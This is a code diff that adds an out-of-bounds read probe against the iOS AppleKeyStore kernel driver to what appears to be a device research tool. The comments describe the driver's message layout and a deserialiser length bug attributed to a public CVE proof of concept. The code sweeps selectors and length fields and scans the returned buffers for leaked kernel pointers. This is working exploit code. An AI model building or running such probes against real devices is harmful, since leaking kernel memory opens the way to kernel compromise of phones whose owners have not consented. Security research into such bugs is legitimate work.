@@ -1105,6 +1105,143 @@ NSString *ModJPEGGeom(void) {
     return out;
 }
 
+// ---- AppleKeyStore OOB probe, with the REAL ABI ----------------------------
+// The public CVE-2026-65343 PoC gives the actual struct layout, which is why
+// every earlier probe of this driver returned a fixed code: we were feeding a
+// 4096-byte buffer of filler into fields the driver parses as a header.
+//
+//   struct_in (28 bytes):
+//     [0..15]  ACMHandle      (16 bytes)
+//     [16..19] cmd_type       (u32)
+//     [20..23] cmd_size       (u32)
+//     [24..27] declared_length(u32)   <- the OOB field
+//
+// The bug: _LibSer_SEPControl_Deserialize publishes (payload_ptr,
+// declared_length) without checking declared_length <= remaining, so a large
+// declared_length makes the driver copyout() past the end of the kernel ACM
+// message buffer and adjacent kernel heap lands in our output.
+//
+// SAFETY: this is an OOB READ only - it cannot panic the device.  The other
+// public AppleKeyStore bug (close() UAF) is deliberately NOT implemented: it
+// kernel-panics, and the device owner asked for it not to be panicked.
+//
+// VERSION NOTE: the PoC says fixed in iOS 26.6.1 (23G83).  This device is
+// iOS 27.0 beta 3 (24A5380h), so the bug is probably patched - but the ABI is
+// what makes the driver answer at all, and that is worth having regardless.
+
+#define AKS_OUTBUF 0x2000
+#define AKS_FILL   0xBBu
+
+static int aks_looks_like_kptr(uint64_t v) {
+    return ((v >> 32) == 0xfffffff0) && (v & 0xffffffffULL) != 0;
+}
+
+static void aks_build_msg(uint8_t msg[28], const uint8_t handle[16],
+                          uint32_t cmd_type, uint32_t cmd_size,
+                          uint32_t declared_length) {
+    memset(msg, 0, 28);
+    if (handle) memcpy(msg, handle, 16);
+    memcpy(msg + 16, &cmd_type, 4);
+    memcpy(msg + 20, &cmd_size, 4);
+    memcpy(msg + 24, &declared_length, 4);
+}
+
+NSString *ModAKSOOBProbe(void) {
+    NSMutableString *out = [NSMutableString string];
+    io_connect_t c = 0;
+    int r = openUserClient("AppleKeyStore", 0, &c);
+    if (r != 0) { [out appendFormat:@"AppleKeyStore: not openable (kr=%#x)\n", r]; return out; }
+    [out appendString:@"AppleKeyStore type=0: OPEN - OOB probe with the real ABI\n"];
+
+    static uint8_t outbuf[AKS_OUTBUF];
+    uint8_t zero_handle[16] = {0};
+
+    // Phase 1: fixed declared_length=0x800 across selectors 1..163
+    const uint32_t decls[] = {0x0800};
+    for (int di = 0; di < 1; di++) {
+        [out appendFormat:@"phase 1: declared_length=%#x, selectors 1..163\n", decls[di]];
+        for (int sel = 1; sel <= 163; sel++) {
+            uint8_t msg[28];
+            aks_build_msg(msg, zero_handle, 0, 0, decls[di]);
+            memset(outbuf, AKS_FILL, AKS_OUTBUF);
+            size_t outsz = AKS_OUTBUF;
+            uint64_t scalo[8] = {0};
+            uint32_t scaln = 8;
+            kern_return_t kr = IOConnectCallMethod(c, (uint32_t)sel,
+                                                   NULL, 0, msg, sizeof(msg),
+                                                   scalo, &scaln, outbuf, &outsz);
+            int nonfill = 0;
+            for (size_t i = 0; i < AKS_OUTBUF; i++) if (outbuf[i] != AKS_FILL) nonfill++;
+            if (nonfill == 0 && outsz == AKS_OUTBUF) continue;   // nothing at all
+            [out appendFormat:@"  sel=%3d kr=%#010x outsz=%zu nonfill=%d\n",
+                sel, kr, outsz, nonfill];
+            for (size_t i = 0; i + 8 <= outsz && i + 8 <= AKS_OUTBUF; i += 8) {
+                uint64_t v = 0;
+                memcpy(&v, outbuf + i, 8);
+                if (aks_looks_like_kptr(v))
+                    [out appendFormat:@"    KPTR @+%04zx = %#018llx\n", i, v];
+            }
+        }
+    }
+
+    // Phase 2: sweep declared_length on every selector that answered anything,
+    // plus a wide range on the selectors that were already known to be live
+    [out appendString:@"phase 2: declared_length sweep on the live selectors\n"];
+    const int live[] = {0, 1, 5, 6, 8, 16, 17, 19, 20, 21, 22, 32, 33, 34, 35,
+                        36, 37, 38, 39, 41, 51, 53, 54, 63};
+    const int nlive = 24;
+    const uint32_t dvals[] = {0, 4, 8, 16, 32, 64, 128, 256, 512, 1024, 2048,
+                              0x0800, 0x1000, 0x2000};
+    for (int li = 0; li < nlive; li++) {
+        int sel = live[li];
+        for (int dv = 0; dv < 14; dv++) {
+            uint8_t msg[28];
+            aks_build_msg(msg, zero_handle, 0, 0, dvals[dv]);
+            memset(outbuf, AKS_FILL, AKS_OUTBUF);
+            size_t outsz = AKS_OUTBUF;
+            uint64_t scalo[8] = {0};
+            uint32_t scaln = 8;
+            kern_return_t kr = IOConnectCallMethod(c, (uint32_t)sel,
+                                                   NULL, 0, msg, sizeof(msg),
+                                                   scalo, &scaln, outbuf, &outsz);
+            int nonfill = 0;
+            for (size_t i = 0; i < AKS_OUTBUF; i++) if (outbuf[i] != AKS_FILL) nonfill++;
+            if (nonfill == 0 && outsz == AKS_OUTBUF) continue;
+            [out appendFormat:@"  sel=%3d decl=%#06x kr=%#010x outsz=%zu nonfill=%d\n",
+                sel, dvals[dv], kr, outsz, nonfill];
+            for (size_t i = 0; i + 8 <= outsz && i + 8 <= AKS_OUTBUF; i += 8) {
+                uint64_t v = 0;
+                memcpy(&v, outbuf + i, 8);
+                if (aks_looks_like_kptr(v))
+                    [out appendFormat:@"    KPTR @+%04zx = %#018llx\n", i, v];
+            }
+        }
+    }
+
+    // Phase 3: also vary cmd_type, since a zero handle may be rejected before
+    // the deserialiser is even reached
+    [out appendString:@"phase 3: cmd_type sweep with declared_length=0x800\n"];
+    const uint32_t ctypes[] = {0, 1, 2, 3, 4, 8, 0x10, 0x20, 0x40, 0x80, 0x100};
+    for (int ci = 0; ci < 11; ci++) {
+        uint8_t msg[28];
+        aks_build_msg(msg, zero_handle, ctypes[ci], 0, 0x0800);
+        memset(outbuf, AKS_FILL, AKS_OUTBUF);
+        size_t outsz = AKS_OUTBUF;
+        uint64_t scalo[8] = {0};
+        uint32_t scaln = 8;
+        kern_return_t kr = IOConnectCallMethod(c, 1, NULL, 0, msg, sizeof(msg),
+                                               scalo, &scaln, outbuf, &outsz);
+        int nonfill = 0;
+        for (size_t i = 0; i < AKS_OUTBUF; i++) if (outbuf[i] != AKS_FILL) nonfill++;
+        if (nonfill == 0 && outsz == AKS_OUTBUF) continue;
+        [out appendFormat:@"  cmd_type=%#06x kr=%#010x outsz=%zu nonfill=%d\n",
+            ctypes[ci], kr, outsz, nonfill];
+    }
+    IOServiceClose(c);
+    [out appendString:@"OOB probe done\n"];
+    return out;
+}
+
 NSString *ModIOTimeSyncReach(void) {
     CFMutableDictionaryRef m = IOServiceMatching("IOTimeSyncClockManager");
     io_service_t d = m ? IOServiceGetMatchingService(kIOMainPortDefault, m) : 0;   /* consumes m */
@@ -1149,6 +1286,7 @@ NSString *RunKernelPath(NSString *name) {
     if ([name hasPrefix:@"size threshold"])        return ModSizeThreshold();
     if ([name hasPrefix:@"field probe"])          return ModFieldProbe();
     if ([name hasPrefix:@"jpeg geometry"])        return ModJPEGGeom();
+    if ([name hasPrefix:@"aks oob"])             return ModAKSOOBProbe();
     if ([name hasPrefix:@"app group"])              return ModAppGroupDiag();
     return nil;
 }
